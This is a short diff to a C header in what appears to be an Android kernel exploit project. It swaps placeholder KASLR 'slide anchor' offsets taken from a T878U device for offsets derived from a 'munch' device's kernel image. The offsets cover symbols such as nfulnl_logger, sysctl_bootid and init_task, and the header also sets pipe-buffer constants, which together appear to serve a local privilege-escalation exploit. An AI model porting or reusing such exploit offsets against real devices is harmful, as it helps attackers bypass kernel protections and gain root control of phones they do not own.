@@ -125,17 +125,16 @@
 #define PIPE_BUFFER_SLOTS 32
 #define PIPE_BUFFER_SIZE 0x28
 
-/* SLIDE anchors — from firmware/kernel.Image kallsyms (T878U offset.h:98-103
- * reused as alias source; munch derivation will refine via
- * target_extract.py + llvm-objdump in Codespace. T878U values kept as
- * placeholders that produce plausible KASLR alias math — replace when
- * target_extract.py lands. */
-#define SLIDE_NFULNL_LOGGER_OFF 0x31a3e70ULL       /* T878U placeholder */
-#define SLIDE_LOGGERS_0_1_OFF 0x31a3d98ULL
-#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0x02ef61f8ULL
+/* SLIDE anchors — derived from firmware/kernel.Image 49M shipped carve
+ * (boot.img[4096:+0x3048810], KIMAGE 0xffffff8008080000) via
+ * shipped.elf kallsyms (vmlinux-to-elf 135k, init_task landmark 0x2d9c1c0) +
+ * llvm-objdump -t. Fast DATA path: OFF = VA - KIMAGE. */
+#define SLIDE_NFULNL_LOGGER_OFF 0x02d92478ULL       /* T878U 0x31a3e70 -> munch 0x2d92478 (nfulnl_logger) */
+#define SLIDE_LOGGERS_0_1_OFF 0x02d923a0ULL         /* T878U 0x31a3d98 -> munch 0x2d923a0 (loggers) */
+#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0x032ea2c4ULL /* T878U 0x02ef61f8 -> munch 0x32ea2c4 (sysctl_bootid on 4.19) */
 #define SLIDE_INIT_TASK_OFF INIT_TASK_OFF
 #define SLIDE_ROOT_TASK_GROUP_OFF ROOT_TASK_GROUP_OFF
-#define SLIDE_SYSCTL_BOOTID_OFF 0x03249f98ULL
+#define SLIDE_SYSCTL_BOOTID_OFF 0x032ea2c4ULL       /* T878U 0x03249f98 -> munch 0x32ea2c4 (sysctl_bootid) */
 #define SLIDE_NFULNL_LOGGER_IMAGE (KIMAGE_TEXT_BASE + SLIDE_NFULNL_LOGGER_OFF)
 #define SLIDE_LOGGERS_0_1_IMAGE (KIMAGE_TEXT_BASE + SLIDE_LOGGERS_0_1_OFF)
 #define SLIDE_RANDOM_BOOT_ID_DATA_IMAGE (KIMAGE_TEXT_BASE + SLIDE_RANDOM_BOOT_ID_DATA_OFF)
